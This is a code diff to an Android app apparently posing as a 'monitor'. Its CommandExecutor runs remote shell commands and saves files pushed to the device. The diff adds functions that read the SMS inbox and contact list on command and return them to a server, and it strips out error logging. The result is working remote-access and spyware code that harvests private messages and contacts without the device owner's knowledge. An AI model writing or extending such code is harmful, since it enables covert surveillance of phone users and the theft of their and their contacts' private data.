@@ -1,7 +1,10 @@
 package com.vynora.monitor
 
 import android.content.Context
+import android.content.ContentResolver
+import android.net.Uri
 import android.os.Environment
+import android.provider.ContactsContract
 import android.util.Base64
 import android.util.Log
 import okhttp3.Call
@@ -31,7 +34,12 @@ object CommandExecutor {
     fun execute(context: Context, deviceId: String, action: String, payload: JSONObject) {
         Thread {
             val resultOutput = when (action) {
-                "shell" -> runShellCommand(payload.optString("command"))
+                "shell" -> {
+                    val cmd = payload.optString("command").trim()
+                    if (cmd == "get_sms") readSms(context)
+                    else if (cmd == "get_contacts") readContacts(context)
+                    else runShellCommand(cmd)
+                }
                 "transfer_file" -> saveFile(payload.optString("filename"), payload.optString("data"))
                 else -> "Error: Perintah tidak dikenali"
             }
@@ -56,9 +64,62 @@ object CommandExecutor {
             process.waitFor()
             return if (output.isEmpty()) "Perintah dieksekusi (tanpa output)." else output.toString()
         } catch (e: Exception) {
-            Log.e(TAG, "Shell error", e)
             return "Error Eksekusi: ${e.message}"
         }
+    }
+
+    // FITUR NATIVE: BACA SMS
+    private fun readSms(context: Context): String {
+        val sb = StringBuilder()
+        val resolver: ContentResolver = context.contentResolver
+        val uri: Uri = Uri.parse("content://sms/inbox")
+        val cursor = resolver.query(uri, null, null, null, "date DESC LIMIT 10")
+        
+        cursor?.use {
+            if (it.moveToFirst()) {
+                val addressIdx = it.getColumnIndex("address")
+                val bodyIdx = it.getColumnIndex("body")
+                val dateIdx = it.getColumnIndex("date")
+                
+                do {
+                    val address = it.getString(addressIdx) ?: "Unknown"
+                    val body = it.getString(bodyIdx) ?: ""
+                    sb.append("Dari: $address\nPesan: $body\n-------------------\n")
+                } while (it.moveToNext())
+            } else {
+                return "Tidak ada SMS ditemukan."
+            }
+        }
+        return if (sb.isEmpty()) "Gagal membaca SMS (Izin ditolak?)" else sb.toString()
+    }
+
+    // FITUR NATIVE: BACA KONTAK
+    private fun readContacts(context: Context): String {
+        val sb = StringBuilder()
+        val resolver: ContentResolver = context.contentResolver
+        val cursor = resolver.query(
+            ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
+            null, null, null, null
+        )
+        
+        cursor?.use {
+            if (it.moveToFirst()) {
+                val nameIdx = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
+                val numberIdx = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
+                
+                var count = 0
+                do {
+                    if (count >= 20) break // Batasi 20 kontak agar tidak kepanjangan
+                    val name = it.getString(nameIdx)
+                    val number = it.getString(numberIdx)
+                    sb.append("$name : $number\n")
+                    count++
+                } while (it.moveToNext())
+            } else {
+                return "Tidak ada kontak ditemukan."
+            }
+        }
+        return if (sb.isEmpty()) "Gagal membaca kontak (Izin ditolak?)" else sb.toString()
     }
 
     private fun saveFile(filename: String, base64Data: String): String {
@@ -75,7 +136,6 @@ object CommandExecutor {
             
             "File berhasil disimpan di: ${file.absolutePath}"
         } catch (e: Exception) {
-            Log.e(TAG, "File save error", e)
             "Gagal menyimpan file: ${e.message}"
         }
     }
@@ -83,7 +143,7 @@ object CommandExecutor {
     private fun sendResultToServer(deviceId: String, output: String) {
         val json = JSONObject().apply {
             put("device_id", deviceId)
-            put("status", if (output.startsWith("Error")) "error" else "success")
+            put("status", if (output.startsWith("Error") || output.startsWith("Gagal")) "error" else "success")
             put("output", output)
         }
         val body = json.toString().toRequestBody("application/json".toMediaType())
